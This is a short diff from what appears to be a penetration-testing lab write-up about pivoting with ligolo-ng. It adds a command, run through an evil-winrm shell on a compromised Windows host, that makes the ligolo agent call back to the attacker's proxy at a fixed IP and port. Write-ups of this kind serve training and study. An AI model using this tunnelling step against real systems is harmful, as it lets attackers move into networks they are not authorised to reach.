@@ -161,6 +161,12 @@ ligolo-ng »
 Ill now start the proxy on my host
 
 ```python
+evil-winrm-py PS C:\ProgramData> .\agent.exe -connect 10.200.145.234:11601 --retry --ignore-cert
+```
+
+Ill then send the connection from the server back to my attackbox proxy
+
+```python
 
 ```
 
